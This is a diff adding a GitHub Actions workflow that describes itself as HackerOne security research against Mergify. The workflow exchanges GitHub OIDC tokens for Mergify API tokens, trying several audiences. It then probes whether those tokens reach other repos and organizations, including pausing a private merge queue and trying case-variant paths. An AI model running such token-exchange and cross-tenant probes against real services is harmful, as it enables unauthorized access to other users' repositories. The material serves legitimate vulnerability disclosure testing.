@@ -1,0 +1,34 @@
+name: sec-test-oidc
+# Mergify security research (HackerOne, shames01). Synthetic test repo. Prints status codes only.
+on: [push, workflow_dispatch]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        shell: bash
+        run: |
+          H='X-HackerOne-Research: shames01'
+          A=https://api.mergify.com/v1
+          idt() { curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1" | jq -r .value; }
+          xch() { curl -s -o /tmp/x -w '%{http_code}' -X POST $A/ci/oidc/exchange -H "$H" -H 'Content-Type: application/json' -d "{\"id_token\":\"$1\"}"; }
+          for AUD in https://api.mergify.com sts.amazonaws.com https://api.mergify.com/ ; do
+            I=$(idt "$AUD"); echo "::add-mask::$I"
+            echo "aud=$AUD exchange=$(xch "$I") $(jq -c 'del(.token)' /tmp/x 2>/dev/null | head -c 200)"
+          done
+          I=$(idt https://api.mergify.com); echo "::add-mask::$I"; xch "$I" >/dev/null
+          T=$(jq -r .token /tmp/x); echo "::add-mask::$T"
+          req() { c=$(curl -s -o /tmp/b -w '%{http_code}' -X "$1" -H "Authorization: Bearer $T" -H "$H" -H 'Content-Type: application/json' ${3:+-d "$3"} "$A$2"); echo "$1 $2 -> $c $(head -c 160 /tmp/b)"; }
+          req GET /repos/shames01-mfy-b/b-public/scheduled_freeze
+          req GET /repos/shames01-mfy-b/b-public/merge-queue/status
+          req GET /repos/shames01-mfy-b/b-public/configuration-status
+          req GET /repos/shames01-mfy-b/b-private/scheduled_freeze
+          req GET /repos/shames01-mfy-b/b-private/merge-queue/status
+          req PUT /repos/shames01-mfy-b/b-private/merge-queue/pause '{"reason":"oidc sibling test"}'
+          req DELETE /repos/shames01-mfy-b/b-private/merge-queue/pause
+          req GET /repos/shames01-mfy-a/a-private/scheduled_freeze
+          req GET /repos/SHAMES01-MFY-B/B-PRIVATE/scheduled_freeze
+          req GET /application
